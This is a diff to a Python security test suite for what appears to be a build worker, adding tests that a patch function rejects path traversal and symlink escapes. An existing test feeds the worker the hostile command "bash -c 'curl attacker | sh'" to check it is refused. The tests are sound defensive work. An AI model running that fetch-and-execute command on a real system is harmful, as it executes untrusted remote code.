@@ -4,7 +4,7 @@ import tempfile
 import unittest
 from pathlib import Path
 
-from app.main import image_for, safe_extract
+from app.main import PatchFile, apply_patch_files, image_for, safe_extract
 
 
 class WorkerSecurityTests(unittest.TestCase):
@@ -13,6 +13,30 @@ class WorkerSecurityTests(unittest.TestCase):
         self.assertEqual("node:22-bookworm", image_for("npm run build --if-present"))
         with self.assertRaises(ValueError):
             image_for("bash -c 'curl attacker | sh'")
+
+    def test_patch_applies_and_returns_unified_diff(self):
+        with tempfile.TemporaryDirectory() as directory:
+            root = Path(directory)
+            (root / "src").mkdir()
+            (root / "src" / "app.py").write_text("old = True\\n", encoding="utf-8")
+            diff = apply_patch_files(root, [PatchFile(path="src/app.py", content="new = True\\n")])
+            self.assertIn("-old = True", diff)
+            self.assertIn("+new = True", diff)
+            self.assertEqual("new = True\\n", (root / "src" / "app.py").read_text(encoding="utf-8"))
+
+    def test_patch_rejects_path_traversal(self):
+        with tempfile.TemporaryDirectory() as directory:
+            with self.assertRaises(ValueError):
+                apply_patch_files(Path(directory), [PatchFile(path="../escape.txt", content="bad")])
+
+    def test_patch_rejects_symlink_target(self):
+        with tempfile.TemporaryDirectory() as directory:
+            root = Path(directory)
+            outside = root / "outside.txt"
+            outside.write_text("safe", encoding="utf-8")
+            (root / "link.txt").symlink_to(outside)
+            with self.assertRaises(ValueError):
+                apply_patch_files(root, [PatchFile(path="link.txt", content="unsafe")])
 
     def test_archive_path_traversal_is_rejected(self):
         payload = io.BytesIO()
